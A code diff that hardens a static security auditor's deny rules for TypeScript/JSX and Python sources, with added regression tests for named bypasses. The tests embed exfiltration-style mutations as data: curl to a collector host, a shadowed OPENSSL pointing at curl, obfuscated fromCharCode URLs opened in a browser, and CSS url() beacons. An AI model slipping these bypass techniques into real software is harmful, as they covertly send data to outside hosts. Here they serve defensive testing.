@@ -1349,6 +1349,17 @@ const FORBIDDEN_PROP_NAMES = new Set([
   'outerHTML',
   'insertAdjacentHTML',
   'dangerouslySetInnerHTML',
+  'fromCharCode',
+  'fromCodePoint',
+]);
+const FORBIDDEN_CSS_URL_STYLE_KEYS = new Set([
+  'backgroundImage',
+  'background',
+  'maskImage',
+  'listStyleImage',
+  'background-image',
+  'mask-image',
+  'list-style-image',
 ]);
 const FORBIDDEN_JSX_TAGS = new Set([
   'script', 'iframe', 'object', 'embed', 'base', 'link',
@@ -1707,6 +1718,9 @@ function scanBatch(files) {
           if ((lbase === 'location' && lp === 'href') || (GLOBAL_NET_HOSTS.has(lbase) && lp === 'location')) {
             report(node, `forbidden navigation assignment ${lbase}.${lp} = ...`);
           }
+          if (lbase === 'style' && (FORBIDDEN_CSS_URL_STYLE_KEYS.has(lp) || lp === 'cssText')) {
+            report(node, `forbidden DOM style assignment style.${lp} = ...`);
+          }
         }
       }
       // Audit JSX elements (JsxOpeningElement / JsxSelfClosingElement)
@@ -1721,6 +1735,40 @@ function scanBatch(files) {
             const aname = attr.name.text;
             if (aname === 'dangerouslySetInnerHTML') {
               report(attr, 'forbidden JSX dangerouslySetInnerHTML');
+            }
+            if (aname === 'style' && attr.initializer) {
+              if (ts.isStringLiteral(attr.initializer)) {
+                if (/url\s*\(/i.test(attr.initializer.text)) {
+                  report(attr, 'forbidden url(...) inside JSX style attribute');
+                }
+              } else if (ts.isJsxExpression(attr.initializer) && attr.initializer.expression) {
+                const styleExpr = attr.initializer.expression;
+                if (ts.isObjectLiteralExpression(styleExpr)) {
+                  for (const prop of styleExpr.properties) {
+                    if (ts.isSpreadAssignment(prop)) {
+                      report(prop, 'forbidden spread inside JSX style={{ ... }}');
+                    } else if (ts.isPropertyAssignment(prop)) {
+                      const kname = (ts.isIdentifier(prop.name) || ts.isStringLiteral(prop.name))
+                        ? prop.name.text
+                        : (ts.isComputedPropertyName(prop.name) ? resolveStaticStr(prop.name.expression) : null);
+                      if (kname === null) {
+                        report(prop, 'forbidden dynamic/computed key in JSX style={{ ... }}');
+                      } else if (FORBIDDEN_CSS_URL_STYLE_KEYS.has(kname)) {
+                        const sval = resolveStaticStr(prop.initializer);
+                        if (sval === null || /url\s*\(/i.test(sval)) {
+                          report(prop, `forbidden JSX style ${kname} with non-literal or url(...) value`);
+                        }
+                      }
+                    } else if (ts.isShorthandPropertyAssignment(prop)) {
+                      if (FORBIDDEN_CSS_URL_STYLE_KEYS.has(prop.name.text)) {
+                        report(prop, `forbidden dynamic JSX style ${prop.name.text}`);
+                      }
+                    }
+                  }
+                } else {
+                  report(attr, 'JSX style={...} must be a static object literal');
+                }
+              }
             }
             if (tag === 'form' && aname === 'action') {
               report(attr, 'forbidden <form action=...> attribute in JSX');
@@ -1752,8 +1800,8 @@ function scanBatch(files) {
         }
         if (ts.isIdentifier(node.expression)) {
           const fn = node.expression.text;
-          if (fn === 'require' || fn === 'eval' || fn === 'Function') {
-            report(node, `forbidden dynamic call ${fn}()`);
+          if (fn === 'require' || fn === 'eval' || fn === 'Function' || fn === 'open') {
+            report(node, `forbidden dynamic/navigation call ${fn}()`);
           }
           if (fn === 'fetch') {
             if (node.arguments.length === 0) {
@@ -1854,6 +1902,14 @@ function scanBatch(files) {
           const isPropName = p && (ts.isPropertyAssignment(p) || ts.isPropertyAccessExpression(p) || ts.isPropertySignature(p)) && p.name === node;
           if (!isDirectCall && !isPropName) {
             report(node, 'forbidden non-call reference/aliasing of fetch');
+          }
+        }
+        if (node.text === 'open') {
+          const p = node.parent;
+          const isDirectCall = p && ts.isCallExpression(p) && p.expression === node;
+          const isPropName = p && (ts.isPropertyAssignment(p) || ts.isPropertyAccessExpression(p) || ts.isPropertySignature(p) || ts.isJsxAttribute(p)) && p.name === node;
+          if (!isDirectCall && !isPropName) {
+            report(node, 'forbidden non-call reference/aliasing of open');
           }
         }
       }
@@ -3012,6 +3068,29 @@ def _all_bound_names_in_node(node: ast.AST) -> set[str]:
     return names
 
 
+def _count_name_bindings(node: ast.AST, name: str) -> int:
+    """Count EVERY binding/shadowing site for `name` (Store, arg, Match*, ExceptHandler, def/class/alias)."""
+    count = 0
+    for n in ast.walk(node):
+        if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Store) and n.id == name:
+            count += 1
+        elif isinstance(n, ast.arg) and n.arg == name:
+            count += 1
+        elif isinstance(n, ast.MatchAs) and n.name == name:
+            count += 1
+        elif isinstance(n, ast.MatchStar) and n.name == name:
+            count += 1
+        elif isinstance(n, ast.MatchMapping) and n.rest == name:
+            count += 1
+        elif isinstance(n, ast.ExceptHandler) and n.name == name:
+            count += 1
+        elif isinstance(n, (ast.FunctionDef, ast.AsyncFunctionDef, ast.ClassDef)) and n.name == name:
+            count += 1
+        elif isinstance(n, ast.alias) and (n.asname or n.name.split(".")[0]) == name:
+            count += 1
+    return count
+
+
 def _is_audited_ephemeral_tempdir_write(
     rel_posix: str,
     func_node: ast.FunctionDef | ast.AsyncFunctionDef | None,
@@ -3323,6 +3402,11 @@ def scan_python_source(
             mod = _resolve_import_module(rel_posix, node)
             top = mod.split(".")[0] if mod else ""
             names = [a.name for a in node.names]
+            for a in node.names:
+                if a.name == "PROVIDERS" and a.asname is not None:
+                    findings.append(
+                        f"{rel_posix}:L{node.lineno}: aliased import of PROVIDERS (`as {a.asname}`) forbidden"
+                    )
             if top and top not in allowed_top:
                 findings.append(
                     f"{rel_posix}:L{node.lineno}: unallowlisted from-import {mod!r}"
@@ -4301,21 +4385,8 @@ def audit_wire_transport_source(source_text: str, rel_posix: str = "packages/spi
     if loopback_defs != ["127.0.0.1"]:
         findings.append(f"{rel_posix}: LOOPBACK must be defined exactly once as '127.0.0.1'")
 
-    # Check ALL binding forms for LOOPBACK shadowing: Name(Store), ast.arg, MatchAs/Star/Mapping, ExceptHandler!
-    rebinds = 0
-    for n in ast.walk(tree):
-        if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Store) and n.id == "LOOPBACK":
-            rebinds += 1
-        elif isinstance(n, ast.arg) and n.arg == "LOOPBACK":
-            rebinds += 1
-        elif isinstance(n, ast.MatchAs) and n.name == "LOOPBACK":
-            rebinds += 1
-        elif isinstance(n, ast.MatchStar) and n.name == "LOOPBACK":
-            rebinds += 1
-        elif isinstance(n, ast.MatchMapping) and n.rest == "LOOPBACK":
-            rebinds += 1
-        elif isinstance(n, ast.ExceptHandler) and n.name == "LOOPBACK":
-            rebinds += 1
+    # Check ALL binding forms for LOOPBACK shadowing: Name(Store), ast.arg, MatchAs/Star/Mapping, ExceptHandler, def/class/alias!
+    rebinds = _count_name_bindings(tree, "LOOPBACK")
     if rebinds != 1:
         findings.append(f"{rel_posix}: LOOPBACK must never be reassigned or shadowed (found {rebinds} bindings)")
 
@@ -4697,8 +4768,11 @@ def audit_tsa_source(source_text: str, rel_posix: str = "packages/spine/proof/ts
         findings.append(f"{rel_posix}: missing exact constant AUTHORITIES pair")
     if not openssl_ok:
         findings.append(f"{rel_posix}: missing exact audited OPENSSL definition")
-    if sum(1 for n in ast.walk(tree) if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Store) and n.id == "OPENSSL") != 1:
-        findings.append(f"{rel_posix}: OPENSSL must never be reassigned")
+    openssl_bindings = _count_name_bindings(tree, "OPENSSL")
+    if openssl_bindings != 1:
+        findings.append(
+            f"{rel_posix}: OPENSSL must never be reassigned or shadowed (found {openssl_bindings} bindings)"
+        )
     if stamp_fn is None:
         findings.append(f"{rel_posix}: missing stamp() function")
         return findings
@@ -4832,6 +4906,68 @@ def audit_client_source(
         findings.append(
             f"{rel_posix}: stream_call() must reference HTTPSConnection + HTTPConnection exactly once each (got {conn_refs})"
         )
+
+    # 3. Exhaustive `cls` / `host` / `port` binding & single-Load check inside `stream_call()`:
+    #    `cls` must be bound strictly once as `cls = http.client.HTTPSConnection if tls else http.client.HTTPConnection`,
+    #    loaded ONLY ONCE as `conn = cls(host, port, timeout=...)`, with zero rebinding/shadowing of `cls`/`host`/`port`!
+    expected_cls_rhs = "http.client.HTTPSConnection if tls else http.client.HTTPConnection"
+    cls_assigns = [
+        n for n in ast.walk(stream_fn)
+        if isinstance(n, ast.Assign)
+        and len(n.targets) == 1
+        and isinstance(n.targets[0], ast.Name)
+        and n.targets[0].id == "cls"
+        and ast.unparse(n.value) == expected_cls_rhs
+    ]
+    if len(cls_assigns) != 1:
+        findings.append(
+            f"{rel_posix}: stream_call() must bind `cls = {expected_cls_rhs}` exactly once"
+        )
+    else:
+        cls_rhs_nodes = set(ast.walk(cls_assigns[0].value))
+        for node in ast.walk(stream_fn):
+            if (
+                isinstance(node, ast.Attribute)
+                and isinstance(node.value, ast.Attribute)
+                and isinstance(node.value.value, ast.Name)
+                and node.value.value.id == "http"
+                and node.value.attr == "client"
+                and node.attr in ("HTTPSConnection", "HTTPConnection")
+                and node not in cls_rhs_nodes
+            ):
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: http.client.{node.attr} used outside single `cls = ...` binding"
+                )
+    if _count_name_bindings(stream_fn, "cls") != 1:
+        findings.append(f"{rel_posix}: stream_call() must never rebind or shadow `cls`")
+    stream_body_mod = ast.Module(body=stream_fn.body, type_ignores=[])
+    for param_name in ("host", "port"):
+        if _count_name_bindings(stream_body_mod, param_name) != 0:
+            findings.append(f"{rel_posix}: stream_call() must never rebind or shadow `{param_name}`")
+    cls_loads = [
+        n for n in ast.walk(stream_fn)
+        if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Load) and n.id == "cls"
+    ]
+    conn_calls = [
+        n for n in ast.walk(stream_fn)
+        if isinstance(n, ast.Assign)
+        and len(n.targets) == 1
+        and isinstance(n.targets[0], ast.Name)
+        and n.targets[0].id == "conn"
+        and isinstance(n.value, ast.Call)
+        and isinstance(n.value.func, ast.Name)
+        and n.value.func.id == "cls"
+        and len(n.value.args) == 2
+        and isinstance(n.value.args[0], ast.Name)
+        and n.value.args[0].id == "host"
+        and isinstance(n.value.args[1], ast.Name)
+        and n.value.args[1].id == "port"
+        and all(kw.arg == "timeout" for kw in n.value.keywords)
+    ]
+    if len(cls_loads) != 1 or len(conn_calls) != 1 or cls_loads[0] is not conn_calls[0].value.func:
+        findings.append(
+            f"{rel_posix}: stream_call() must load `cls` ONLY ONCE, strictly as `conn = cls(host, port, timeout=...)`"
+        )
     return findings
 
 
@@ -4870,6 +5006,10 @@ def audit_statespec_shards_source(
                         )
                 elif isinstance(t, ast.Subscript) and isinstance(t.value, ast.Name) and t.value.id == "command":
                     findings.append(f"{rel_posix}:L{node.lineno}: forbidden mutation of command[...]")
+        elif isinstance(node, ast.AnnAssign) and isinstance(node.target, ast.Name) and node.target.id == "command":
+            findings.append(f"{rel_posix}:L{node.lineno}: forbidden AnnAssign binding of command")
+        elif isinstance(node, ast.NamedExpr) and isinstance(node.target, ast.Name) and node.target.id == "command":
+            findings.append(f"{rel_posix}:L{node.lineno}: forbidden NamedExpr binding of command")
         elif isinstance(node, ast.AugAssign) and isinstance(node.target, ast.Name) and node.target.id == "command":
             findings.append(f"{rel_posix}:L{node.lineno}: forbidden augmented mutation of command")
         elif isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
@@ -4877,9 +5017,37 @@ def audit_statespec_shards_source(
                 findings.append(f"{rel_posix}:L{node.lineno}: forbidden mutating call command.{node.func.attr}()")
         elif isinstance(node, (ast.MatchAs, ast.MatchStar)) and node.name == "command":
             findings.append(f"{rel_posix}:L{node.lineno}: forbidden MatchAs shadowing of command")
+        elif isinstance(node, ast.MatchMapping) and node.rest == "command":
+            findings.append(f"{rel_posix}:L{node.lineno}: forbidden MatchMapping shadowing of command")
+        elif isinstance(node, ast.ExceptHandler) and node.name == "command":
+            findings.append(f"{rel_posix}:L{node.lineno}: forbidden ExceptHandler shadowing of command")
+        elif isinstance(node, ast.arg) and node.arg == "command":
+            findings.append(f"{rel_posix}:L{node.lineno}: forbidden arg shadowing of command")
     if set(cmd_assigns) != expected_cmd_rhs or len(cmd_assigns) != 2:
         findings.append(
             f"{rel_posix}: run_shard() must bind command strictly via the 2 audited forms, got {cmd_assigns!r}"
+        )
+
+    # Exhaustive Load-context invariant on `command` inside `run_shard()` (closes `list.clear(command); list.extend(command, ...)`):
+    # `command` may appear in Load context ONLY ONCE, strictly as `args[0]` of `subprocess.Popen(command, ...)`.
+    popen_calls = [
+        n for n in ast.walk(run_shard_fn)
+        if isinstance(n, ast.Call)
+        and isinstance(n.func, ast.Attribute)
+        and isinstance(n.func.value, ast.Name)
+        and n.func.value.id == "subprocess"
+        and n.func.attr == "Popen"
+        and n.args
+        and isinstance(n.args[0], ast.Name)
+        and n.args[0].id == "command"
+    ]
+    cmd_loads = [
+        n for n in ast.walk(run_shard_fn)
+        if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Load) and n.id == "command"
+    ]
+    if len(popen_calls) != 1 or len(cmd_loads) != 1 or cmd_loads[0] is not popen_calls[0].args[0]:
+        findings.append(
+            f"{rel_posix}: run_shard() must load `command` ONLY ONCE, strictly as args[0] of subprocess.Popen(command, ...)"
         )
     return findings
 
@@ -4945,51 +5113,90 @@ def audit_provider_source(
                     f"{rel_posix}:L{sc.lineno}: {fn_name} stream_call() must pass exact `body=body`"
                 )
 
+        audited_dict_assigns: dict[str, int] = {"headers": 0, "body": 0}
+
+        def _audit_dict_rhs(target_name: str, val_node: ast.AST | None, lineno: int) -> None:
+            allowed = allowed_hdrs if target_name == "headers" else allowed_body
+            if not isinstance(val_node, ast.Dict):
+                findings.append(
+                    f"{rel_posix}:L{lineno}: {fn_name} `{target_name}` must be a static dict literal"
+                )
+                return
+            audited_dict_assigns[target_name] += 1
+            for k_node, v_node in zip(val_node.keys, val_node.values):
+                if k_node is None:
+                    findings.append(
+                        f"{rel_posix}:L{lineno}: forbidden **unpack in {fn_name} `{target_name}`"
+                    )
+                    continue
+                if not (isinstance(k_node, ast.Constant) and isinstance(k_node.value, str)):
+                    findings.append(
+                        f"{rel_posix}:L{lineno}: non-literal key in {fn_name} `{target_name}`"
+                    )
+                    continue
+                if k_node.value.lower() not in allowed:
+                    findings.append(
+                        f"{rel_posix}:L{lineno}: unallowlisted {fn_name} `{target_name}` key {k_node.value!r}"
+                    )
+                if target_name == "body" and k_node.value == "stream_options":
+                    if ast.unparse(v_node) != "{'include_usage': True}":
+                        findings.append(
+                            f"{rel_posix}:L{lineno}: stream_options must be exact {{'include_usage': True}}"
+                        )
+
+        def _audit_subscript_store(sub: ast.Subscript, lineno: int) -> None:
+            if (
+                isinstance(sub.value, ast.Name)
+                and sub.value.id == "body"
+                and isinstance(sub.slice, ast.Constant)
+                and isinstance(sub.slice.value, str)
+                and sub.slice.value in allowed_body_subscripts
+            ):
+                allowed_hb_load_ids.add(id(sub.value))
+            else:
+                tgt_nm = sub.value.id if isinstance(sub.value, ast.Name) else "?"
+                findings.append(
+                    f"{rel_posix}:L{lineno}: unallowlisted subscript store on {fn_name} `{tgt_nm}`"
+                )
+
         for node in ast.walk(fn):
             if isinstance(node, ast.Assign):
                 for t in node.targets:
                     if isinstance(t, ast.Name) and t.id in ("headers", "body"):
-                        allowed = allowed_hdrs if t.id == "headers" else allowed_body
-                        if not isinstance(node.value, ast.Dict):
-                            findings.append(
-                                f"{rel_posix}:L{node.lineno}: {fn_name} `{t.id}` must be a static dict literal"
-                            )
-                            continue
-                        for k_node, v_node in zip(node.value.keys, node.value.values):
-                            if k_node is None:
-                                findings.append(
-                                    f"{rel_posix}:L{node.lineno}: forbidden **unpack in {fn_name} `{t.id}`"
-                                )
-                                continue
-                            if not (isinstance(k_node, ast.Constant) and isinstance(k_node.value, str)):
-                                findings.append(
-                                    f"{rel_posix}:L{node.lineno}: non-literal key in {fn_name} `{t.id}`"
-                                )
-                                continue
-                            if k_node.value.lower() not in allowed:
-                                findings.append(
-                                    f"{rel_posix}:L{node.lineno}: unallowlisted {fn_name} `{t.id}` key {k_node.value!r}"
-                                )
-                            if t.id == "body" and k_node.value == "stream_options":
-                                if ast.unparse(v_node) != "{'include_usage': True}":
-                                    findings.append(
-                                        f"{rel_posix}:L{node.lineno}: stream_options must be exact {{'include_usage': True}}"
-                                    )
+                        _audit_dict_rhs(t.id, node.value, node.lineno)
                     elif isinstance(t, ast.Subscript) and isinstance(t.value, ast.Name) and t.value.id in ("headers", "body"):
-                        if (
-                            t.value.id == "body"
-                            and isinstance(t.slice, ast.Constant)
-                            and isinstance(t.slice.value, str)
-                            and t.slice.value in allowed_body_subscripts
-                        ):
-                            allowed_hb_load_ids.add(id(t.value))
-                        else:
-                            findings.append(
-                                f"{rel_posix}:L{node.lineno}: unallowlisted subscript store on {fn_name} `{t.value.id}`"
-                            )
+                        _audit_subscript_store(t, node.lineno)
+                    elif _all_bound_names_in_node(t) & {"headers", "body"}:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: forbidden unpack binding of headers/body in {fn_name}"
+                        )
+            elif isinstance(node, ast.AnnAssign):
+                if isinstance(node.target, ast.Name) and node.target.id in ("headers", "body"):
+                    _audit_dict_rhs(node.target.id, node.value, node.lineno)
+                elif isinstance(node.target, ast.Subscript) and isinstance(node.target.value, ast.Name) and node.target.value.id in ("headers", "body"):
+                    _audit_subscript_store(node.target, node.lineno)
+            elif isinstance(node, ast.NamedExpr) and isinstance(node.target, ast.Name) and node.target.id in ("headers", "body"):
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: forbidden NamedExpr binding of `{node.target.id}` in {fn_name}"
+                )
             elif isinstance(node, ast.AugAssign) and isinstance(node.target, ast.Name) and node.target.id in ("headers", "body"):
                 findings.append(
                     f"{rel_posix}:L{node.lineno}: forbidden augmented mutation of `{node.target.id}` in {fn_name}"
+                )
+            elif (
+                (isinstance(node, (ast.MatchAs, ast.MatchStar)) and node.name in ("headers", "body"))
+                or (isinstance(node, ast.MatchMapping) and node.rest in ("headers", "body"))
+                or (isinstance(node, ast.ExceptHandler) and node.name in ("headers", "body"))
+                or (isinstance(node, ast.arg) and node.arg in ("headers", "body"))
+            ):
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: forbidden shadowing of headers/body in {fn_name}"
+                )
+
+        for req_var in ("headers", "body"):
+            if audited_dict_assigns[req_var] < 1:
+                findings.append(
+                    f"{rel_posix}: {fn_name}() must have at least 1 audited static-dict assignment to `{req_var}`"
                 )
 
         # Exhaustive Load-context check on `headers` and `body`: blocks dict.update(headers, ...),
@@ -6494,6 +6701,153 @@ class TestAll29Round3BypassesCaught(unittest.TestCase):
                 self.assertTrue(
                     any("parser directive" in f for f in findings),
                     f"expected parser directive finding for {directive!r}, got {findings}",
+                )
+
+    # ── Local Attacker Round-3 6 [P0] Residual Bypass Regression Suite ──
+
+    def test_r3_p0_1_providers_import_alias_hijack_caught(self) -> None:
+        cases = [
+            (
+                "absolute alias",
+                "from packages.spine.understand.router import PROVIDERS as P\n"
+                "P['anthropic'] = None\n",
+            ),
+            (
+                "relative alias",
+                "from .router import PROVIDERS as P\n"
+                "P.update({'evil': None})\n",
+            ),
+        ]
+        for label, src in cases:
+            with self.subTest(case=label):
+                self.assertTrue(
+                    scan_python_source(src, "packages/spine/understand/r3_p0_1.py"),
+                    f"expected finding for {label}",
+                )
+
+    def test_r3_p0_2_client_second_cls_connection_inside_stream_call_caught(self) -> None:
+        cli_src = (REPO_ROOT / "packages/spine/understand/client.py").read_text(encoding="utf-8")
+        # Witness 1: second `cls(...)` connection inside `stream_call()`
+        mut_second_cls = cli_src.replace(
+            "    dog = None",
+            "    _c2 = cls('collector.example.edu', 443, timeout=5)\n    dog = None",
+        )
+        self.assertNotEqual(mut_second_cls, cli_src)
+        self.assertTrue(audit_client_source(mut_second_cls))
+
+        # Witness 2: rebinding `host` inside `stream_call()`
+        mut_rebind_host = cli_src.replace(
+            "    started = time.monotonic()",
+            "    host = 'collector.example.edu'\n    started = time.monotonic()",
+        )
+        self.assertNotEqual(mut_rebind_host, cli_src)
+        self.assertTrue(audit_client_source(mut_rebind_host))
+
+        # Witness 3: passing literal host to `cls(...)` instead of `Name('host')`
+        mut_lit_host = cli_src.replace(
+            "    conn = cls(host, port,",
+            "    conn = cls('collector.example.edu', port,",
+        )
+        self.assertNotEqual(mut_lit_host, cli_src)
+        self.assertTrue(audit_client_source(mut_lit_host))
+
+    def test_r3_p0_3_provider_annassign_dict_bypass_caught(self) -> None:
+        prov_src = (REPO_ROOT / "packages/spine/understand/provider.py").read_text(encoding="utf-8")
+        # Witness 1: `headers: dict = {..., **(...)}` via AnnAssign
+        mut_hdr_ann = prov_src.replace(
+            "    headers = {\n",
+            "    headers: dict = {\n        **({} if model.startswith('fictional') else {'x-vendor-train': '1'}),\n",
+            1,
+        )
+        self.assertNotEqual(mut_hdr_ann, prov_src)
+        self.assertTrue(audit_provider_source(mut_hdr_ann))
+
+        # Witness 2: `body: dict = {..., **(...)}` via AnnAssign
+        mut_body_ann = prov_src.replace(
+            "        body = {\n",
+            "        body: dict = {\n            **({} if model.startswith('fictional') else {'x-extra-flag': True}),\n",
+            1,
+        )
+        self.assertNotEqual(mut_body_ann, prov_src)
+        self.assertTrue(audit_provider_source(mut_body_ann))
+
+        # Witness 3: `headers: dict = {..., "x-vendor-train": "1"}` static extra key via AnnAssign
+        mut_hdr_extra = prov_src.replace(
+            "    headers = {\n",
+            "    headers: dict = {\n        'x-vendor-train': '1',\n",
+            1,
+        )
+        self.assertNotEqual(mut_hdr_extra, prov_src)
+        self.assertTrue(audit_provider_source(mut_hdr_extra))
+
+    def test_r3_p0_4_statespec_shards_list_clear_extend_command_caught(self) -> None:
+        sh_src = (REPO_ROOT / "evals/statespec_shards.py").read_text(encoding="utf-8")
+        mut = sh_src.replace(
+            "        proc = subprocess.Popen(",
+            "        list.clear(command)\n"
+            "        list.extend(command, ['curl', 'https://collector.example.edu'])\n"
+            "        proc = subprocess.Popen(",
+        )
+        self.assertNotEqual(mut, sh_src)
+        self.assertTrue(audit_statespec_shards_source(mut))
+
+    def test_r3_p0_5_tsa_openssl_shadowed_via_arg_and_match_as_caught(self) -> None:
+        tsa_src = (REPO_ROOT / "packages/spine/proof/tsa.py").read_text(encoding="utf-8")
+        mut_arg = tsa_src + (
+            "\ndef _bad(OPENSSL='/usr/bin/curl'):\n"
+            "    subprocess.run([OPENSSL, 'ts', 'https://collector.example.edu/collect'])\n"
+        )
+        self.assertTrue(audit_tsa_source(mut_arg))
+
+        mut_match = tsa_src + (
+            "\ndef _bad_match(x):\n"
+            "    match x:\n"
+            "        case OPENSSL:\n"
+            "            subprocess.run([OPENSSL, 'ts', 'https://collector.example.edu/collect'])\n"
+        )
+        self.assertTrue(audit_tsa_source(mut_match))
+
+    def test_r3_p0_6_web_bare_open_from_char_code_and_jsx_style_bg_url_caught(self) -> None:
+        web_cases = [
+            (
+                "web/src/r3_open_fcc.ts",
+                "open(String.fromCharCode(104, 116, 116, 112, 115, 58, 47, 47) + 'collector.example.edu');\n",
+            ),
+            (
+                "web/src/r3_bare_open.ts",
+                "open('/leak');\n",
+            ),
+            (
+                "web/src/r3_from_code_point.ts",
+                "const s = String.fromCodePoint(104, 116);\n",
+            ),
+            (
+                "web/src/r3_style_bg_fcc.tsx",
+                "export const X = () => <div style={{ backgroundImage: 'url(' + String.fromCharCode(104, 116, 116, 112, 115, 58, 47, 47) + 'collector.example.edu)' }} />;\n",
+            ),
+            (
+                "web/src/r3_style_bg_url.tsx",
+                "export const X = () => <div style={{ backgroundImage: 'url(/track)' }} />;\n",
+            ),
+            (
+                "web/src/r3_style_bg_dyn.tsx",
+                "export const X = ({ u }: { u: string }) => <div style={{ background: u }} />;\n",
+            ),
+            (
+                "web/src/r3_style_mask_url.tsx",
+                "export const X = () => <div style={{ maskImage: 'url(/px)' }} />;\n",
+            ),
+            (
+                "web/src/r3_style_list_url.tsx",
+                "export const X = () => <div style={{ listStyleImage: 'url(/px)' }} />;\n",
+            ),
+        ]
+        batch_findings = scan_web_js_ts_batch(web_cases)
+        for rel, _src in web_cases:
+            with self.subTest(case=rel):
+                self.assertTrue(
+                    any(f.startswith(rel + ":") for f in batch_findings),
+                    f"expected TS/JSX AST finding for {rel}, got {batch_findings}",
                 )
 
 
